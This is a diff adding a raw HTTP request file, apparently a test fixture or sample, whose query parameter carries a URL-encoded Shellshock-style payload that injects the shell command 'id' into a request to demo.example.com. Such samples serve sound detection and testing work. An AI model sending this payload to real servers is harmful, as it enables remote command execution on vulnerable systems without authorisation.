@@ -1,0 +1,4 @@
+GET /a?page=()%09{%09:;};%09echo;%09id HTTP/1.1
+Host: demo.example.com
+Connection: close
+
